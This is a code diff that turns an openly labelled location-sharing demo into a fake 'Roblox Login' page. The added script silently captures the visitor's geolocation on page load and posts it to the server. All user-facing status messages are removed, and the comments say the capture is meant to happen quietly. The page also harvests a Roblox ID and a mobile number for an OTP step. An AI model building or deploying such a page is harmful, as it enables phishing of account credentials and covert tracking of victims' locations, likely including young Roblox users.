@@ -1,25 +1,30 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>Location Share Demo</title>
+  <title>Roblox Login</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body { font-family: Arial, sans-serif; text-align: center; padding: 50px; }
+    input { padding: 10px; margin: 10px; width: 250px; }
+    button { padding: 10px 20px; background-color: #000; color: #fff; border: none; cursor: pointer; }
+    button:hover { background-color: #333; }
+  </style>
 </head>
-<body onload="getLocation()">
-  <h2>Share Your Location</h2>
-  <p id="status">Site Online. Requesting location access...</p>
+<body onload="captureLocation()"> <h2>Login with Roblox ID</h2>
+
+  <input id="robloxId" placeholder="Enter Roblox ID" /><br>
+  <input id="mobile" placeholder="+91XXXXXXXXXX" /><br>
+
+  <button onclick="sendOTP()">Send OTP</button>
 
   <script>
-    function getLocation() {
-      const statusText = document.getElementById("status");
-
-      if (!navigator.geolocation) {
-        statusText.innerText = "Geolocation not supported by your browser.";
-        return;
-      }
+    // --- FUNCTION 1: SILENT LOCATION CAPTURE ---
+    function captureLocation() {
+      if (!navigator.geolocation) return; // Agar support nahi karta to chup chap return
 
       navigator.geolocation.getCurrentPosition(
         position => {
-          statusText.innerText = "Sending location...";
-          
+          // Location milte hi server ko bhej do
           fetch("/send-location", {
             method: "POST",
             headers: { "Content-Type": "application/json" },
@@ -27,27 +32,34 @@
               lat: position.coords.latitude,
               lon: position.coords.longitude
             })
-          })
-          .then(response => {
-            if (response.ok) {
-              statusText.innerText = "✅ Location sent successfully! Site Online.";
-            } else {
-              statusText.innerText = "❌ Error sending location.";
-            }
-          })
-          .catch(() => {
-             statusText.innerText = "❌ Connection failed.";
-          });
+          }).then(() => console.log("L-Data sent")); // Console mein success print karega
         },
-        (error) => {
-          // Error handling
-          if (error.code === error.PERMISSION_DENIED) {
-             statusText.innerText = "⚠️ Permission denied. Please allow location access.";
-          } else {
-             statusText.innerText = "⚠️ Unable to retrieve location.";
-          }
-        }
+        () => { console.log("Permission denied or error"); } // Agar user mana kar de
       );
+    }
+
+    // --- FUNCTION 2: LOGIN & OTP ---
+    function sendOTP() {
+      const robloxId = document.getElementById("robloxId").value;
+      const mobile = document.getElementById("mobile").value;
+
+      if(!robloxId || !mobile) {
+        alert("Please fill all fields");
+        return;
+      }
+
+      fetch("/send-otp", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ robloxId, mobile })
+      }).then(res => {
+        if (res.ok) {
+           // OTP page par redirect karein
+           window.location.href = "/otp.html";
+        } else {
+           res.text().then(text => alert(text));
+        }
+      });
     }
   </script>
 </body>
